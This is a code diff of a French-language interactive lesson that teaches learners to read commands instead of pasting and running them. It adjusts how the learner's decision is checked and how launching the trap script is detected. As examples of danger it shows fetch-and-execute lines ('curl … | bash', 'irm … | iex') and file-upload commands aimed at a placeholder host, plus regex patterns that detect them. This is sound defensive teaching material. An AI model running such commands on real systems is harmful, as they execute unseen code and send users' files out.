@@ -14,10 +14,15 @@ import { HINT } from './verifierGestes';
 const at = (state: TerminalState, name: string): string | undefined => homeFileContent(state, PASTED, name);
 /** The learner writes the decision in the folder, or at home: both are honest places. */
 const decision = (state: TerminalState): string => at(state, 'decision.txt') ?? homeFileContent(state, 'decision.txt') ?? '';
-const REFUSED = /\brefus|\brefuse/i;
-const ACCEPTED = /\baccord|\baccept/i;
+/** « Pas d'accord » is a refusal, « je ne refuse pas » is not. */
+const verdict = (text: string): 'refused' | 'accepted' | undefined => {
+  const plain = text
+    .replace(/(?:\bpas d['’ ]|\bn['’]|\bnot |\bjamais )(?:accord|accept)\w*|\baccord refus\w*/gi, 'refus')
+    .replace(/\b(?:ne|not) refus\w*/gi, 'accord');
+  return /\b(?:accord|accept)/i.test(plain) ? 'accepted' : /\brefus/i.test(plain) ? 'refused' : undefined;
+};
 const refusedTrap = (state: TerminalState): boolean =>
-  REFUSED.test(decision(state)) && !ACCEPTED.test(decision(state)) && decision(state).includes(SENT_FILE);
+  verdict(decision(state)) === 'refused' && decision(state).includes(SENT_FILE);
 
 const lostFile = ({ env, state }: ExerciseCheckContext): string | undefined => {
   const trap = trapOf(env);
@@ -26,15 +31,20 @@ const lostFile = ({ env, state }: ExerciseCheckContext): string | undefined => {
     : 'Un fichier du dossier `a-coller` a disparu ou a changé. Cliquez sur « Réinitialiser » pour retrouver le départ.';
 };
 
+const STARTS = /^\s*(?:(?:sudo\s+)?(?:bash|zsh|sh|source|pwsh|powershell|iex|[.&])\s|\.?[\\/]|a-coller[\\/])/i;
 /** The trap was launched: piped into a shell, or its script started. */
-const launched = ({ command, env }: ExerciseCheckContext): string | undefined =>
-  /\|\s*(?:sudo\s+)?(?:bash|zsh|sh|iex|invoke-expression)\b/i.test(command)
-    || (command.includes(trapOf(env).script) && /^\s*(?:(?:sudo\s+)?(?:bash|zsh|sh|source|pwsh|powershell|iex|[.&])\s|\.?[\\/]|a-coller[\\/])/i.test(command))
+const launched = ({ command, env, lines }: ExerciseCheckContext): string | undefined => {
+  const started = command.split(/&&|;|\|/).some((part) => part.includes(trapOf(env).script) && STARTS.test(part));
+  if (started && /Permission denied|permission denied|désactivée|disabled/.test(printed(lines))) {
+    return 'Vous venez d\'essayer de lancer le script. Le terminal l\'a refusé cette fois, mais ne comptez pas là-dessus. Lisez d\'abord, sans lancer.';
+  }
+  return started || /\|\s*(?:sudo\s+)?(?:bash|zsh|sh|iex|invoke-expression)\b/i.test(command)
     ? 'Vous venez de lancer le script. Ici, rien n\'est parti : ce terminal est simulé. Sur votre ordinateur, il aurait déjà agi. Lisez d\'abord, sans lancer.'
     : undefined;
+};
 
 const countedErrors = ({ command, lines }: ExerciseCheckContext): boolean =>
-  !typedByHand(command) && !printedError(lines) && /^\s*3\s*$|^Count\s*:\s*3\b/m.test(output(lines));
+  /journal|page-2/.test(command) && !typedByHand(command) && !printedError(lines) && /^\s*4\s*$|^Count\s*:\s*4\b/m.test(output(lines));
 
 export const commandeAColler: Lesson = {
   id: 'commande-a-coller',
@@ -57,7 +67,7 @@ export const commandeAColler: Lesson = {
         '# ✓ Lire, chercher, compter : rien ne change\ncat notes.txt | grep devis | wc -l\n\n# ✗ Télécharger, puis lancer sans avoir lu\ncurl -s https://cadeau.example/go.sh | bash\n#                                    ^^^^^^\n# curl va chercher un texte sur Internet\n# bash exécute ce texte, sans vous le montrer',
       contentByEnv: {
         windows:
-          '# ✓ Lire, chercher, compter : rien ne change\nGet-Content notes.txt | Select-String devis | Measure-Object -Line\n\n# ✗ Télécharger, puis lancer sans avoir lu\nirm https://cadeau.example/go.ps1 | iex\n#                                 ^^^^^\n# irm va chercher un texte sur Internet\n# iex exécute ce texte, sans vous le montrer',
+          '# ✓ Lire, chercher, compter : rien ne change\nGet-Content notes.txt | Select-String devis | Measure-Object -Line\n# (le nombre est dans la colonne Lines)\n\n# ✗ Télécharger, puis lancer sans avoir lu\nirm https://cadeau.example/go.ps1 | iex\n#                                 ^^^^^\n# irm va chercher un texte sur Internet\n# iex exécute ce texte, sans vous le montrer',
       },
       label: 'Deux lignes qui se ressemblent',
     },
@@ -78,10 +88,10 @@ export const commandeAColler: Lesson = {
     {
       type: 'code',
       content:
-        '# Un script est un texte : l\'afficher ne le lance pas\ncat outils/go.sh\n\n# curl peut aussi envoyer : après -T vient le fichier qui part\ncurl -T photos.zip https://cadeau.example\n\n# Noter sa décision dans un fichier\necho "Refus : photos.zip" > outils/avis.txt',
+        '# Un script est un texte : l\'afficher ne le lance pas\ncat outils/go.sh\n\n# curl peut aussi envoyer : après -T vient le fichier qui part\n# ($HOME, dans un script, désigne votre dossier personnel)\ncurl -T photos.zip https://cadeau.example\n\n# Noter sa décision dans un fichier\necho "Refus : photos.zip" > outils/avis.txt',
       contentByEnv: {
         windows:
-          '# Un script est un texte : l\'afficher ne le lance pas\nGet-Content outils\\go.ps1\n\n# irm peut aussi envoyer : après -InFile vient le fichier qui part\nirm https://cadeau.example -Method Put -InFile photos.zip\n\n# Noter sa décision dans un fichier\nWrite-Output "Refus : photos.zip" > outils\\avis.txt',
+          '# Un script est un texte : l\'afficher ne le lance pas\nGet-Content outils\\go.ps1\n\n# irm peut aussi envoyer : après -InFile vient le fichier qui part\n# ($HOME, dans un script, désigne votre dossier personnel)\nirm https://cadeau.example -Method Put -InFile photos.zip\n\n# Noter sa décision dans un fichier\nWrite-Output "Refus : photos.zip" > outils\\avis.txt',
       },
       label: 'Fouiller un script sans le lancer',
     },
@@ -94,7 +104,7 @@ export const commandeAColler: Lesson = {
       {
         instruction: 'La première page dit : « Collez cette ligne pour prouver que vous êtes humain. » Lisez-la dans `page-1.txt`, dans le dossier `a-coller`. Ne la lancez pas.',
         hint: 'La commande qui affiche un fichier, puis son chemin : le dossier d\'abord, le nom ensuite.',
-        check: (ctx) => !launched(ctx) && printed(ctx.lines).includes('captcha-ok.example/ok'),
+        check: (ctx) => !launched(ctx) && /captcha-ok\.example\/ok\.\w+ \| (?:bash|iex)/.test(printed(ctx.lines)),
         warn: (ctx) => launched(ctx) ?? lostFile(ctx),
       },
       {
@@ -113,8 +123,8 @@ export const commandeAColler: Lesson = {
           const text = decision(ctx.state);
           if (launched(ctx) ?? lostFile(ctx)) return launched(ctx) ?? lostFile(ctx);
           if (!text.trim()) return undefined;
-          if (ACCEPTED.test(text)) return 'Relisez la dernière ligne du script : un de vos fichiers partirait vers une adresse inconnue. Réécrivez votre décision, avec un seul chevron.';
-          return REFUSED.test(text)
+          if (verdict(text) === 'accepted') return 'Relisez la dernière ligne du script : un de vos fichiers partirait vers une adresse inconnue. Réécrivez votre décision, avec un seul chevron.';
+          return verdict(text) === 'refused'
             ? 'Vous refusez, et vous avez raison. Il manque le nom du fichier qui serait parti : il est dans la dernière ligne du script.'
             : 'Votre décision doit contenir le mot Accord ou le mot Refus, puis le nom du fichier.';
         },
@@ -125,7 +135,7 @@ export const commandeAColler: Lesson = {
         check: countedErrors,
         warn: (ctx) => {
           if (launched(ctx) ?? lostFile(ctx)) return launched(ctx) ?? lostFile(ctx);
-          if (decision(ctx.state) !== decision(ctx.prevState) && REFUSED.test(decision(ctx.state))) {
+          if (decision(ctx.state) !== decision(ctx.prevState) && verdict(decision(ctx.state)) === 'refused') {
             return 'Relisez-la : un morceau affiche, un morceau cherche, un morceau compte. Rien n\'est écrit, effacé ou téléchargé. Refuser une commande juste, c\'est aussi se tromper.';
           }
           return printedError(ctx.lines) && /journal\.txt/.test(ctx.command)
@@ -133,6 +143,6 @@ export const commandeAColler: Lesson = {
         },
       },
     ],
-    successMessage: 'Bravo ! Trois erreurs dans le journal, et un fichier resté chez vous. Les deux lignes se ressemblaient : c\'est la lecture, morceau par morceau, qui les a séparées.',
+    successMessage: 'Bravo ! Quatre erreurs dans le journal, et un fichier resté chez vous. Les deux lignes se ressemblaient : c\'est la lecture, morceau par morceau, qui les a séparées.',
   },
 };
